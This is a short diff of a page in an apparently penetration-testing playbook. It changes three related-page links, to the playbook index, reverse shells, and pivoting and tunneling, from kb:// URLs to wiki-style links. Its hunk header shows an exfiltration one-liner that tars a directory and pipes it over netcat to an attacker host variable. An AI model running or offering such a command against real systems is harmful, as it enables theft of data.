@@ -52,6 +52,6 @@ tar czf - /interesting | nc $LHOST 443
 
 ## Related
 
-- [Pentest Playbook — Index](kb://11-security-playbook-pentest-playbook-index)
-- [Reverse Shells & Payloads](kb://11-security-playbook-reverse-shells)
-- [Pivoting & Tunneling](kb://11-security-playbook-pivoting-tunneling)
+- [[11 Security/playbook/pentest-playbook-index|Pentest Playbook — Index]]
+- [[11 Security/playbook/reverse-shells|Reverse Shells & Payloads]]
+- [[11 Security/playbook/pivoting-tunneling|Pivoting & Tunneling]]
